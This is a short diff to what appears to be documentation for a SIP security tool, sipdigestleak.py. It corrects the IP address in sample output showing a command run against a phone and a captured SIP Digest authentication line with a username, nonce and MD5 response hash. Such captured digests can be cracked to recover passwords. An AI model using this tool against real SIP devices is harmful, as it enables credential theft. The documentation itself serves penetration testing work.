@@ -79,5 +79,5 @@ $ python3 sipdigestleak.py -i 192.168.2.235
 [<=] Received BYE with digest
 [=>] Request 200 Ok
 
-Auth=Digest username="pepelux", realm="asterisk", nonce="lcwnqoz0", uri="sip:100@192.168.2.220:56583;transport=UDP", response="31fece0d4ff6fd524c1d4c9482e99bb2", algorithm=MD5
+Auth=Digest username="pepelux", realm="asterisk", nonce="lcwnqoz0", uri="sip:100@192.168.2.235:56583;transport=UDP", response="31fece0d4ff6fd524c1d4c9482e99bb2", algorithm=MD5
 ```
